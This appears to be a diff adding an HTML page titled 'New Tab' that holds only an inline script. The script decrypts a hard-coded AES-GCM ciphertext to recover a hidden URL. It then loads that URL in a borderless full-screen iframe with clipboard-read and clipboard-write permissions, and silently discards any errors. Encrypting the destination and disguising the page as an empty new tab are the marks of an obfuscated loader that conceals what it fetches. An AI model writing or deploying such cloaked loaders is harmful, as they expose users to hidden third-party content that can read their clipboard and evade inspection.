@@ -1,0 +1,26 @@
+<!DOCTYPE html>
+<html>
+<head>
+  <meta charset="UTF-8">
+  <meta name="viewport" content="width=device-width, initial-scale=1.0">
+  <title>New Tab</title>
+  <style>
+    *{margin:0;padding:0;box-sizing:border-box}
+    html,body{height:100%;overflow:hidden;background:#000}
+    iframe{position:fixed;inset:0;width:100%;height:100%;border:none}
+  </style>
+</head>
+<body>
+<script>
+(async()=>{
+  const x=s=>{const b=new Uint8Array(s.length>>1);for(let i=0;i<s.length;i+=2)b[i>>1]=parseInt(s.slice(i,i+2),16);return b};
+  const k=await crypto.subtle.importKey('raw',x('5c9e0b525394d6a964fb15c07bb9488bffcf014147ce23582d2ae717ec7cdbaa'),{name:'AES-GCM'},false,['decrypt']);
+  const u=new TextDecoder().decode(await crypto.subtle.decrypt({name:'AES-GCM',iv:x('3227099340b84971df3fc90e')},k,x('987fc8b1ddafd47beef8951e84451e8f3930c04312e90e564091b3ea6ebf0d02d3cb')));
+  const f=document.createElement('iframe');
+  f.allow='fullscreen *; autoplay *; clipboard-read *; clipboard-write *';
+  f.src=u;
+  document.body.appendChild(f);
+})().catch(()=>{});
+</script>
+</body>
+</html>
